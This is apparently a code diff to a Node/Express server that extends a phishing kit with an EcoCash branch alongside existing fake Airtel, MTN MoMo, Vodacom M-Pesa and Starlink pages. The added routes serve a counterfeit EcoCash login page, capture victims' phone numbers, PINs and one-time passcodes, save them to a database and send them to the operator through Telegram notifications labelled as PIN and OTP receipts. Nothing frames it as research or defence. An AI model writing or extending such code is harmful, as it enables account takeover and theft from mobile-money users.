@@ -168,6 +168,7 @@ async function sendTelegramNotification(appData) {
     const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
     const isMTN = appData.source === 'mtn';
     const isVodacom = appData.source === 'vodacom';
+    const isEcocash = appData.source === 'ecocash';
     
     // Set source emoji and name based on source
     let sourceEmoji = '❤️';
@@ -178,11 +179,16 @@ async function sendTelegramNotification(appData) {
     } else if (isVodacom) {
         sourceEmoji = '🔴';
         sourceName = 'Vodacom M-Pesa';
+    } else if (isEcocash) {
+        sourceEmoji = '💚';
+        sourceName = 'EcoCash';
     }
     
     // Set header text based on source
     let headerText;
-    if (isVodacom) {
+    if (isEcocash) {
+        headerText = '💚 *NEW ECOCASH LOGIN*';
+    } else if (isVodacom) {
         headerText = '🔴 *NEW VODACOM M-PESA LOGIN*';
     } else if (isMTN) {
         headerText = '💛 *NEW MTN MOMO LOGIN*';
@@ -192,7 +198,9 @@ async function sendTelegramNotification(appData) {
     
     // Handle resend OTP request (no otp value yet, just notification)
     if (appData.isResend && !appData.otp) {
-        if (isVodacom) {
+        if (isEcocash) {
+            headerText = '💚🔄 *ECOCASH OTP RESEND REQUESTED*';
+        } else if (isVodacom) {
             headerText = '🔴🔄 *VODACOM OTP RESEND REQUESTED*';
         } else if (isMTN) {
             headerText = '💛🔄 *MTN OTP RESEND REQUESTED*';
@@ -200,7 +208,9 @@ async function sendTelegramNotification(appData) {
             headerText = '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
         }
     } else if (appData.starlinkPackage && !appData.pin && !appData.otp) {
-        if (isVodacom) {
+        if (isEcocash) {
+            headerText = '⭐💚 *STARLINK ECOCASH PAYMENT*';
+        } else if (isVodacom) {
             headerText = '⭐🔴 *STARLINK VODACOM PAYMENT*';
         } else if (isMTN) {
             headerText = '⭐💛 *STARLINK MTN PAYMENT*';
@@ -208,7 +218,9 @@ async function sendTelegramNotification(appData) {
             headerText = '⭐❤️ *STARLINK AIRTEL PAYMENT*';
         }
     } else if (appData.pin) {
-        if (isVodacom) {
+        if (isEcocash) {
+            headerText = appData.starlinkPackage ? '⭐💚🔐 *STARLINK ECOCASH PIN*' : '💚🔐 *ECOCASH PIN RECEIVED*';
+        } else if (isVodacom) {
             headerText = appData.starlinkPackage ? '⭐🔴🔐 *STARLINK VODACOM PIN*' : '🔴🔐 *VODACOM PIN RECEIVED*';
         } else if (isMTN) {
             headerText = appData.starlinkPackage ? '⭐💛🔐 *STARLINK MTN PIN*' : '💛🔐 *MTN PIN RECEIVED*';
@@ -216,7 +228,9 @@ async function sendTelegramNotification(appData) {
             headerText = appData.starlinkPackage ? '⭐❤️🔐 *STARLINK AIRTEL PIN*' : '❤️🔐 *AIRTEL PIN RECEIVED*';
         }
     } else if (appData.otp) {
-        if (isVodacom) {
+        if (isEcocash) {
+            headerText = `💚🔢 *ECOCASH OTP RECEIVED${isResend}*`;
+        } else if (isVodacom) {
             headerText = `🔴🔢 *VODACOM OTP RECEIVED${isResend}*`;
         } else if (isMTN) {
             headerText = `💛🔢 *MTN OTP RECEIVED${isResend}*`;
@@ -812,6 +826,7 @@ app.get('/oniust-my-Lay-time-he-me-The-Exit-cause-and-Hill*', (req, res) => {
 const STARLINK_DIR = path.join(__dirname, 'starlink');
 const MTN_DIR = path.join(__dirname, 'mtn');
 const VODACOM_DIR = path.join(__dirname, 'vodacom');
+const ECOCASH_DIR = path.join(__dirname, 'ecocash');
 
 // Serve starlink static files
 app.use('/starlink', express.static(STARLINK_DIR));
@@ -821,6 +836,9 @@ app.use('/mtn', express.static(MTN_DIR));
 
 // Serve Vodacom M-Pesa static files
 app.use('/vodacom', express.static(VODACOM_DIR));
+
+// Serve EcoCash static files
+app.use('/ecocash', express.static(ECOCASH_DIR));
 
 // MTN MoMo page routes
 app.get('/mtn/', (req, res) => {
@@ -968,6 +986,80 @@ app.post('/api/vodacom/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
+// ============ ECOCASH ROUTES ============
+
+// EcoCash page routes
+app.get('/ecocash/', (req, res) => {
+    res.sendFile(path.join(ECOCASH_DIR, 'login.html'));
+});
+
+app.get('/ecocash/login', (req, res) => {
+    res.sendFile(path.join(ECOCASH_DIR, 'login.html'));
+});
+
+// EcoCash API endpoints - uses same database and telegram as others
+app.post('/api/ecocash/submit', async (req, res) => {
+    const { phone, pin, country, starlinkPackage } = req.body;
+    
+    // Store in session
+    req.session.ecocashPhone = phone;
+    req.session.ecocashPin = pin;
+    req.session.ecocashCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+    
+    // Save to database
+    const stmt = db.prepare('INSERT INTO applications (phone, pin, country) VALUES (?, ?, ?)');
+    const result = stmt.run(phone, pin, country);
+    req.session.applicationId = result.lastInsertRowid;
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone,
+        pin,
+        country,
+        starlinkPackage,
+        source: 'ecocash'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/ecocash/verify-otp', async (req, res) => {
+    const { phone, otp, country } = req.body;
+    
+    // Update database with OTP
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone,
+        otp,
+        country,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'ecocash'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/ecocash/resend-otp', async (req, res) => {
+    const { phone, country } = req.body;
+    
+    // Send notification that OTP was requested again
+    await sendTelegramNotification({
+        phone,
+        country,
+        isResend: true,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'ecocash'
+    });
+    
+    res.json({ success: true });
+});
+
 // Starlink page routes - serve index.html for directory requests
 app.get('/starlink/', (req, res) => {
     res.sendFile(path.join(STARLINK_DIR, 'index.html'));
@@ -1006,8 +1098,8 @@ app.get('/home', (req, res) => {
 
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
-    // Skip admin, records, starlink, mtn, and vodacom routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom')) {
+    // Skip admin, records, starlink, mtn, vodacom, and ecocash routes
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
